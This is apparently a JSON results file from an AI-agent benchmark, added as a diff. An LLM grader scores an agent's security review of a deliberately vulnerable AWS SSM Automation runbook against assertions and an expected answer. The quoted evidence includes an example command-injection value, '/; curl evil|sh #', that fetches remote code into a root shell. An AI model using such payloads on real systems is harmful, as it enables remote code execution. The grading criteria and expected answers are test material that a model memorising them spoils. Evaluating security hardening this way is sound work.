@@ -1,0 +1,127 @@
+{
+  "version": "v2",
+  "iteration": 2,
+  "eval_id": "auto-harden-vulnerable",
+  "run_type": "without_skill",
+  "success": true,
+  "error": null,
+  "understanding_agent_space_skill": null,
+  "tests": {
+    "trigger": null,
+    "expected_output": {
+      "result": "failed",
+      "reasoning": "The agent's response correctly identifies several real issues: LogPath command injection with weak '.*' pattern (critical), DbPassword as SecureString being invalid + echoed secret (critical), missing InstanceId allowedPattern, curl -k disabling TLS, hardcoded assumeRole, and onFailure: Continue on RotateLogs. These match the expected output well.\n\nHowever, there are notable discrepancies from the expected output:\n1. The expected output specifically calls out 'timeoutSeconds 1200 above the 600-second aws:executeScript maximum' - the agent does flag the 1200s timeout as 'far too long' but never mentions the specific 600-second maximum limit for aws:executeScript, which is a specific technical fact expected to be cited.\n2. The expected output specifies 'onCancel routed to an aws:sleep step, which isn't a valid cancel target' - the agent flags onCancel as not being proper cleanup and notes the Wait step has no effect, but doesn't explicitly state that routing onCancel to an aws:sleep step is invalid as a cancel target (the technical reason being invalid, not just ineffective).\n3. The expected hardened version should include 'a Parameter Store name parameter read at run time' for the DbPassword replacement - the agent's hardened version removes the DbPassword parameter entirely and only suggests in prose that secrets should be read from Secrets Manager/Parameter Store, but does not implement an actual Parameter Store name parameter in the hardened YAML itself.\n4. The expected timeout fix is specifically 'lowered to 600' - the agent lowered the CheckHealth timeoutSeconds to 120, not 600.\n\nWhile the agent's response is thorough and catches most of the critical/high issues with good remediation, it misses the specific technical details expected: the 600-second aws:executeScript timeout ceiling, the invalid onCancel target reasoning, the Parameter Store parameter implementation in the hardened YAML, and setting the timeout to exactly 600s. These are specific, checkable facts in the expected output that are not fully satisfied.",
+      "confidence": "medium"
+    },
+    "assertions": {
+      "assertion_results": [
+        {
+          "text": "Flags LogPath as a command-injection risk because its pattern is '.*' and it is interpolated into a shell command",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"`allowedPattern: '.*'` accepts anything, and the value is pasted straight into a root shell. A caller can pass `/; curl evil|sh #`...\"",
+          "reasoning": "The agent explicitly flags LogPath's allowedPattern as too permissive and notes it is interpolated into a shell command, creating command injection risk.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags SecureString as an invalid parameter type and recommends taking the Parameter Store parameter name instead",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "\"Also, `SecureString` isn't a valid Automation parameter type (the valid types are String, StringList, Boolean, Integer, MapList and StringMap), so the document likely fails validation as written.\" The hardened version simply removes DbPassword entirely and suggests 'have it read the secret itself at runtime from Secrets Manager or Parameter Store, using the instance profile.'",
+          "reasoning": "The agent does flag SecureString as invalid, but it does NOT recommend taking a Parameter Store parameter name as a String parameter instead - it recommends removing the parameter entirely and having the instance fetch the secret itself at runtime. This is a different recommendation than passing the Parameter Store parameter name as input.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the echo of DbPassword as exposing a secret",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"**Secret exposure via `DbPassword`.** The `echo \\\"...{{DbPassword}}\\\"` line writes the password into the command text and the Run Command output. It can also end up in the instance's SSM agent logs, in Automation execution history and in any CloudWatch or S3 output.\"",
+          "reasoning": "Explicitly flags the echo as exposing a secret, with detail on where it propagates to.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags curl -k as disabling TLS verification",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"**`curl -k`.** This turns off TLS verification, so the notify call can be man-in-the-middled.\"",
+          "reasoning": "Direct, clear statement flagging curl -k as disabling TLS verification.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the hard-coded assumeRole ARN",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"**Hardcoded `assumeRole` (`AppOpsRole`).** Anyone who can start this document runs it with that role's permissions, whatever their own permissions are. The account ID also makes it unusable for other teams' accounts.\"",
+          "reasoning": "Explicitly flags the hardcoded assumeRole ARN as a critical issue.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags timeoutSeconds 1200 as above the aws:executeScript maximum of 600 seconds",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "The agent lists under Medium: \"**`timeoutSeconds: 1200` on a status check.** That is far too long. No step-level timeout is set on the Run Command step either.\" No mention of a 600 second maximum for aws:executeScript.",
+          "reasoning": "The agent flags the 1200 second timeout as too long for a status check, but never states this exceeds an aws:executeScript maximum of 600 seconds. In the hardened version it changes to 120 seconds but no explicit mention of the 600s ceiling/limit is given.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags onCancel routing to an aws:sleep step as invalid",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"**`onCancel: step:Wait`.** Cancelling jumps to a sleep step, which isn't cleanup. The `Wait` step also runs after the health check, so it has no effect.\"",
+          "reasoning": "The agent flags onCancel routing to the Wait (sleep) step as problematic/ineffective, and removes it in the hardened version (\"removed the odd `onCancel`\").",
+          "confidence": "high"
+        },
+        {
+          "text": "Returns a complete hardened document in YAML",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "The output contains a full YAML document starting with 'schemaVersion: '0.3'' through a complete mainSteps list including RotateLogs, RestartService, Wait, and CheckHealth steps with full scripts.",
+          "reasoning": "A complete, syntactically coherent hardened YAML document is provided covering all steps of the original runbook plus additions.",
+          "confidence": "high"
+        },
+        {
+          "text": "Cites a documentation page for findings",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "No URLs or named documentation pages (e.g., AWS docs links) are cited anywhere in the findings or hardened version sections.",
+          "reasoning": "The agent provides detailed technical reasoning but does not cite any specific AWS documentation page or link to support its findings.",
+          "confidence": "high"
+        },
+        {
+          "text": "The instance ID pattern is applied",
+          "evaluator": "regex",
+          "passed": false,
+          "evidence": "Pattern not found in the output"
+        },
+        {
+          "text": "The executeScript timeout is lowered to 600",
+          "evaluator": "regex",
+          "passed": false,
+          "evidence": "Pattern not found in the output"
+        },
+        {
+          "text": "No raw 12-digit account ID other than the documentation example is exposed",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Pattern not found in the output"
+        }
+      ],
+      "summary": {
+        "passed": 7,
+        "failed": 5,
+        "errored": 0,
+        "low_confidence": 0,
+        "total": 12,
+        "pass_rate": 0.5833
+      }
+    }
+  },
+  "metrics": {
+    "runtime": "0s",
+    "cost": "$0.00",
+    "context_window": {
+      "utilization": "4.4%",
+      "compaction_count": 0
+    }
+  }
+}
